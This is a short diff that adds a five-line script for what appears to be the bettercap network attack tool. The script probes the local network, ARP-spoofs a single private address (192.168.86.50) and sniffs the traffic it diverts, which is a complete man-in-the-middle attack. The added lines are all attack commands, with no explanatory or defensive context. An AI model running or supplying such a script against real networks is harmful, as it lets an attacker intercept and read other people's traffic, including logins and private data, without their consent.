@@ -1,0 +1,5 @@
+net.probe on
+net.show
+set arp.spoof.targets 192.168.86.50
+arp.spoof on
+net.sniff on
